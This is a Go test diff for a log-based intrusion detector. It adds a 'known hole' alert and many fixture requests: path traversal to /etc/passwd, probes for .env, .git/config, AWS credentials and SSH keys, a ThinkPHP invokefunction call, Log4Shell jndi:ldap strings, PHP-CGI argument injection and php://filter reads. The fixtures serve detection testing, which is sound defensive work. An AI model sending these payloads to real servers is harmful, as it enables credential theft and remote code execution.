@@ -147,6 +147,7 @@ func TestPackFindsAttacks(t *testing.T) {
 		file      = "high: Path traversal with a successful answer"
 		sqli      = "medium: SQL injection"
 		command   = "medium: Command injection"
+		hole      = "low: Request for a known hole"
 	)
 	users := make([]logged, 0, 5)
 	for i, u := range []string{"admin", "oracle", "test", "pi", "ubuntu"} {
@@ -174,14 +175,14 @@ func TestPackFindsAttacks(t *testing.T) {
 		"login after guessing fast":         {append(wrong(6, time.Second, "root"), accepted), []string{login, brute}},
 		"sudo, summary only":                {[]logged{sudo(0, 1, "   alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/sh"), sudo(time.Minute, 2, "   alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/sh")}, []string{sudoThree}},
 		"sudo, as Debian logs it":           {[]logged{sudo(0, 1, pam), sudo(3*time.Minute, 2, pam), sudo(3*time.Minute, 3, pam)}, []string{sudoRuns}},
-		"gobuster":                          {gobuster, []string{scan}},
-		"gobuster through a proxy":          {proxied, []string{scan}},
+		"gobuster":                          {gobuster, []string{hole, scan}},
+		"gobuster through a proxy":          {proxied, []string{hole, scan}},
 		"traversal, as sent by curl":        {get("/../../../../etc/passwd", 400), []string{traversal}},
 		"traversal, encoded":                {get("/static/%2e%2e%2f%2e%2e%2fetc%2fpasswd", 404), []string{traversal}},
 		"traversal, encoded twice":          {get("/static/..%252f..%252fetc/passwd", 404), []string{traversal}},
 		"traversal, backslash":              {get("/a/..%5c..%5cwindows/win.ini", 404), []string{traversal}},
 		"traversal in Java servers":         {get("/app/..;/manager/html", 404), []string{traversal}},
-		"traversal behind an alias":         {get("/static../.git/config", 404), []string{traversal}},
+		"traversal behind an alias":         {get("/static../.git/config", 404), []string{hole, traversal}},
 		"traversal that works":              {get("/cgi-bin/.%2e/.%2e/.%2e/etc/passwd", 200), []string{file}},
 		"traversal in the query":            {get("/view?page=../../../../etc/passwd%00", 200), []string{file}},
 		"absolute file in the query":        {get("/view?page=/etc/passwd", 302), []string{traversal}},
@@ -263,6 +264,25 @@ func TestPackFindsAttacks(t *testing.T) {
 		"scan for archives":               {many(20, time.Second, attacker, "GET", "/backup%d.tar.zst", 404), []string{scan}},
 		"a crawler after the blog moved":  {many(20, time.Second, home, "GET", "/2024/05/post-%d/", 404), []string{scan}},
 		"a page with pictures of another": {many(20, 20*time.Millisecond, home, "GET", "/r%d", 404), []string{scan}},
+
+		"hole, settings":             {get("/.env", 404), []string{hole}},
+		"hole, settings of an app":   {get("/laravel/.env", 200), []string{hole}},
+		"hole, repository":           {get("/.git/config", 200), []string{hole}},
+		"hole, head of a repository": {get("/.git/HEAD", 403), []string{hole}},
+		"hole, cloud":                {get("/.aws/credentials", 404), []string{hole}},
+		"hole, phpunit":              {get("/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php", 404), []string{hole}},
+		"hole, boa":                  {get("/boaform/admin/formLogin?username=ec8&psd=ec8", 404), []string{hole}},
+		"hole, HNAP":                 {get("/HNAP1/", 404), []string{hole}},
+		"hole, wordpress":            {get("/wp-config.php.bak", 404), []string{hole}},
+		"hole, key":                  {get("/.ssh/id_rsa", 404), []string{hole}},
+		"hole, thinkphp":             {get("/index.php?s=/index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=md5", 200), []string{hole}},
+		"hole, log4j in the query":   {get("/?x=$%7Bjndi:ldap://198.51.100.9/a%7D", 200), []string{hole}},
+		"hole, log4j in the path":    {get("/$%7Bjndi:ldap://198.51.100.9/a%7D", 404), []string{hole}},
+		"hole, log4j in the agent":   {[]logged{web(0, attacker, "GET", "/", 200, "${jndi:ldap://198.51.100.9/a}")}, []string{hole}},
+		"hole, log4j in a search":    {get("/search?x=$%7Bjndi:ldap://198.51.100.9/a%7D&faq=", 200), []string{hole}},
+		"hole, PHP as CGI":           {get("/hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", 200), []string{hole}},
+		"hole, PHP input":            {get("/v?f=php://input", 200), []string{hole}},
+		"hole, PHP filter":           {get("/v?f=php://filter/convert.base64-encode/resource=index", 200), []string{hole}},
 	} {
 		t.Run(name, func(t *testing.T) {
 			if got := newSentry(t).read(t, tc.lines); !slices.Equal(got, tc.want) {
